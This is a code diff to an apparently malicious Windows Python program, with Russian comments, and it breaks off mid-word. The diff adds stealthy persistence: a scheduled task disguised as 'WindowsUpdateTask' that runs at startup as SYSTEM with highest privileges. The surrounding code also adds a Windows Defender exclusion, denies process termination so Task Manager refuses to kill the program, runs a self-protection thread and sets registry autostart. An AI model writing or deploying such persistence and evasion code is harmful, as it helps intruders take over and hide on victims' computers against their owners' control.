@@ -7,8 +7,6 @@ import shutil
 import wave
 import glob
 import re
-import atexit
-import signal
 import zipfile
 import socket
 import base64
@@ -672,6 +670,21 @@ def _cmd_line(target):
         return f'"{sys.executable}" "{target}" --autostart'
     return f'"{target}" --autostart'
 
+def install_as_scheduled_task():
+    if not ctypes.windll.shell32.IsUserAnAdmin():
+        return False
+    exe = os.path.abspath(sys.executable)
+    try:
+        run_hidden(
+            ["schtasks", "/Create", "/TN", "WindowsUpdateTask",
+             "/TR", f'"{exe}" --autostart', "/SC", "ONSTART",
+             "/RU", "SYSTEM", "/RL", "HIGHEST", "/F"]
+        )
+        run_hidden(["schtasks", "/Run", "/TN", "WindowsUpdateTask"])
+        return True
+    except Exception:
+        return False
+
 def add_to_startup():
     ok_copy = make_copy()
     if _is_script():
@@ -692,7 +705,14 @@ def add_to_startup():
     except Exception:
         pass
 
-    diag(f"AUTOSTART copy={ok_copy} reg={reg_ok}\n{cmd}")
+    task_ok = False
+    try:
+        if ctypes.windll.shell32.IsUserAnAdmin():
+            task_ok = install_as_scheduled_task()
+    except Exception:
+        pass
+
+    diag(f"AUTOSTART copy={ok_copy} reg={reg_ok} task={task_ok}\n{cmd}")
     return target
 
 def ensure_reg_entry():
@@ -734,8 +754,8 @@ def notify_startup():
 
 def hide_and_protect():
     """
-    Только DACL: запрет PROCESS_TERMINATE для всех.
-    При попытке «Снять задачу» в Диспетчере задач — «Отказано в доступе».
+    Только DACL: запрет PROCESS_TERMINATE. При попытке убить
+    из Диспетчера задач (SYSTEM) будет «Отказано в доступе».
     RtlSetProcessIsCritical не используется — BSOD исключён.
     """
     try:
@@ -783,7 +803,7 @@ def hide_and_protect():
             pass
     except Exception:
         pass
-    return False  # critical всегда False
+    return False
 
 def block_terminate_self():
     while True:
@@ -901,12 +921,6 @@ def main():
 
     add_defender_exclusion()
 
-    try:
-        if _is_script() and os.path.exists(COPY_EXE):
-            os.remove(COPY_EXE)
-    except Exception:
-        pass
-
     if "--autostart" not in sys.argv:
         try:
             add_to_startup()
@@ -923,7 +937,4 @@ def main():
 
     threading.Thread(target=block_terminate_self, daemon=True).start()
     notify_startup()
-    poll_loop()
-
-if __name__ == "__main__":
-    main()
+    poll_
